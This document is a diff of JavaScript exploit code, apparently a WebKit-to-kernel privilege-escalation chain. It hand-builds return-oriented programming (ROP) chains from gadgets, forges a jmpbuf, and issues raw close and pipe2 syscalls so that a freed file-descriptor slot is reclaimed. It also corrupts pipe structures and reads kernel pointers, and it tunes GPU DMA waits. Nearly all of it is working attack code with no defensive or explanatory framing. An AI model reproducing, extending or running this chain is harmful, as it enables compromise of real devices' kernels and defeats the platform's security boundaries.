+      p12fdPg40, p12fdPg41, p12fdPg42, p12fdPg43, p12fdPg44, p12fdPg45, p12fdPg46, p12fdPg47,
+      p12fdPg48, p12fdPg49, p12fdPg50, p12fdPg51, p12fdPg52, p12fdPg53, p12fdPg54, p12fdPg55, p12fdPg56, p12fdPg57, p12fdPg58, p12fdPg59, p12fdPg60, p12fdPg61, p12fdPg62, p12fdPg63, p12fdPg64, p12fdPg65, p12fdPg66, p12fdPg67, p12fdPg68, p12fdPg69, p12fdPg70, p12fdPg71, p12fdPg72, p12fdPg73, p12fdPg74, p12fdPg75, p12fdPg76, p12fdPg77, p12fdPg78, p12fdPg79, p12fdPg80, p12fdPg81, p12fdPg82, p12fdPg83, p12fdPg84, p12fdPg85, p12fdPg86, p12fdPg87, p12fdPg88, p12fdPg89, p12fdPg90, p12fdPg91, p12fdPg92, p12fdPg93, p12fdPg94, p12fdPg95, p12fdPg96, p12fdPg97, p12fdPg98, p12fdPg99, p12fdPg100, p12fdPg101, p12fdPg102, p12fdPg103, p12fdPg104, p12fdPg105, p12fdPg106, p12fdPg107, p12fdPg108, p12fdPg109, p12fdPg110, p12fdPg111, p12fdPg112, p12fdPg113, p12fdPg114, p12fdPg115, p12fdPg116, p12fdPg117, p12fdPg118, p12fdPg119, p12fdPg120, p12fdPg121, p12fdPg122, p12fdPg123, p12fdPg124, p12fdPg125, p12fdPg126, p12fdPg127];
     const p12fdPgSum = p12fdAll.map((s, i) => `p${i}=${s.pays}/${s.ptrs}/${s.nz.toString(16)}/${s.qoff8.toString(16)}`).join(',');
     const p12fdEntries = p12fdAll.map((s, i) => ({ s, i })).
       filter((x) => x.s.pays > 0 && x.s.sampleOff >= 0 && x.s.sampleQ0 > 0n);
@@ -3164,20 +3399,34 @@ if (p12fdTgtOff + 0x18 > 0x1000) {
   p12fdTgtFd = p12fdHitFd - 1;
 }
 if (p12fdTgtOff < 0 || p12fdTgtFd < 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_TGTFAIL', 'fail'); return; }
-p12_frame(6, p12fdTgtFd, 0, 0, 0, 0, 0);
-seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
-triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
-const p12fdClsL = stage_view.getUint32(RESULT_OFF, true), p12fdClsH = stage_view.getUint32(RESULT_OFF + 4, true);
 stage_write64(stage_view, p12fdPipeFdsOff, 0);
-p12_frame(687, stage.backing + p12fdPipeFdsOff, 0, 0, 0, 0, 0);
-seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
+stage_write64(stage_view, p12fdPipeFdsOff + 8, 0);
+// Atomic close(tgtFd) + pipe2(pipeFds, 0) in ONE ROP chain so no WebKit
+// background thread can steal the freed fd slot between the two syscalls.
+p12fdPos = P12FD_CHAIN;
+p12fdPush(targets.pop_rax); p12fdPush(6);
+p12fdPush(targets.pop_rdi); p12fdPush(p12fdTgtFd);
+p12fdPush(trampoline);
+p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + p12fdPipeFdsOff + 0x10);
+p12fdPush(targets.store_rax);
+p12fdPush(targets.pop_rax); p12fdPush(687);
+p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + p12fdPipeFdsOff);
+p12fdPush(targets.pop_rsi); p12fdPush(0);
+p12fdPush(trampoline);
+p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + RESULT_OFF);
+p12fdPush(targets.store_rax);
+p12fdPush(targets.pop_rdi); p12fdPush(stage.backing + JMPBUF_ORIG);
+p12fdPush(targets.ret); p12fdPush(targets.longjmp_fn);
+forgeJmpbufAt(JMPBUF_ROP, targets.pop_rax, stage.backing + P12FD_CHAIN);
 triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
+const p12fdClsL = stage_view.getUint32(p12fdPipeFdsOff + 0x10, true), p12fdClsH = stage_view.getUint32(p12fdPipeFdsOff + 0x14, true);
 const p12fdP2L = stage_view.getUint32(RESULT_OFF, true), p12fdP2H = stage_view.getUint32(RESULT_OFF + 4, true);
 const p12fdPRfd = stage_view.getInt32(p12fdPipeFdsOff, true);
 const p12fdPWfd = stage_view.getInt32(p12fdPipeFdsOff + 4, true);
 probePost('p12fd-pipe2', `tgtFd=${p12fdTgtFd}|tgtOff=0x${p12fdTgtOff.toString(16)}|close=0x${hex32(p12fdClsH)}${hex32(p12fdClsL)}|rv=0x${hex32(p12fdP2H)}${hex32(p12fdP2L)}|rfd=${p12fdPRfd}|wfd=${p12fdPWfd}`);
 if (p12fdP2L !== 0 || p12fdP2H !== 0 || p12fdPRfd < 0 || p12fdPWfd < 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict('P12FD_PIPE_FAIL|pipe2', 'fail'); return; }
 const p12fdSigFd = (p12fdPWfd === p12fdTgtFd) ? p12fdPWfd : ((p12fdPRfd === p12fdTgtFd) ? p12fdPRfd : -1);
+try { window.__p12fdTrace = `tgt=${p12fdTgtFd}|close=0x${hex32(p12fdClsH)}${hex32(p12fdClsL)}|rv=0x${hex32(p12fdP2H)}${hex32(p12fdP2L)}|rfd=${p12fdPRfd}|wfd=${p12fdPWfd}|sigFd=${p12fdSigFd}`; } catch (ignore_trace) {}
 if (p12fdSigFd < 0) { if (!p12fdActiveRestored) { p12fdRestorePrepList([p12fdActive]); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn); p12fdActiveRestored = true; } verdict(`P12FD_PIPE_SLOT_FAIL|tgt=${p12fdTgtFd}|rfd=${p12fdPRfd}|wfd=${p12fdPWfd}`, 'fail'); return; }
 p12_frame(20, 0, 0, 0, 0, 0, 0);
 seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
@@ -3365,7 +3614,7 @@ if (p12fdPostDiag2Lo !== p12fdFcredLo) {
 let p12fdPipePeer = null, p12fdPipeBuf = null, p12fdPipeOps = null, p12fdPipePair = null;
 // Busy-wait capped by P12_SPIN_MS (?spin=<ms>); the old code spun the full
 // 100-150 ms on every call (52 calls = ~7.4 s of blocked main thread).
-const p12fdSpin = (ms) => { const dur = Math.min(ms, P12_SPIN_MS); __perf_counters.spinCalls++; __perf_counters.spinRequestedMs += dur; const p12fdUntil = Date.now() + dur; while (Date.now() < p12fdUntil) {} };
+const p12fdSpin = (ms) => { const dur = Math.min(ms, P12_SPIN_MS); __perf_counters.spinCalls++; __perf_counters.spinRequestedMs += dur; const __st0 = perf_now(); const p12fdUntil = Date.now() + dur; while (Date.now() < p12fdUntil) {} __perf_counters.spinActualMs += perf_now() - __st0; };
 // ---- pipe_peer at pipe+0xE0: safe low32 read ----
 // f_count at P+4 (pipe+0xE4) is high32 of the peer pointer (= same heap
 // high32 as pipePtr, nonzero/not ffffffff). Avoid the high32 read at P+4
@@ -3998,6 +4247,7 @@ const p12GpSub = stage_view.getUint32(RESULT_OFF, true);
 probePost('p12fd-gpu-dma-submit', `io=0x${hex32(p12GpSub)}|src=0x${p12_src_va.toString(16)}|dst=0x${p12CopyVa.toString(16)}|k1=${k1Count}`);
  p12fdSpin(150);
  p12WaitNs = P12_GPU_WAIT_NS;
+ p12WaitKind = 'gpuwait';
  p12_setup_wait(); triggerK1(stage.backing + JMPBUF_ROP, targets.longjmp_fn);
  const p12GpWait = stage_view.getUint32(RESULT_OFF, true);
  probePost('p12fd-gpu-dma-wait', `ns=0x${hex32(p12GpWait)}|wait=${P12_GPU_WAIT_NS / 1000000}ms|k1=${k1Count}`);
@@ -4005,8 +4255,8 @@ probePost('p12fd-gpu-dma-submit', `io=0x${hex32(p12GpSub)}|src=0x${p12_src_va.to
  // Fast path fix: the long wait above was only for this GPU DMA wait.
  // Restore the short wait used by all subsequent p12_setup_wait() calls.
  p12WaitNs = P12_WAIT_NS;
- stage_write64(stage_view, p12_ts_off, 0);
- stage_write64(stage_view, p12_ts_off + 8, p12WaitNs);
+ stage_write64(stage_view, p12_ts_off, Math.floor(p12WaitNs / 1000000000));
+ stage_write64(stage_view, p12_ts_off + 8, p12WaitNs % 1000000000);
 // consume the 8-byte fake-pipe write (resets cnt/in/out), then write back the original leaf
 p12_frame(3, p12fdHitFd, stage.backing + 0x13610, 8);
 seed_result(RESULT_OFF); seed_result(SIGFAIL_OFF); setupSigCall(SIGRET_NO, stage.backing + UC_OFF);
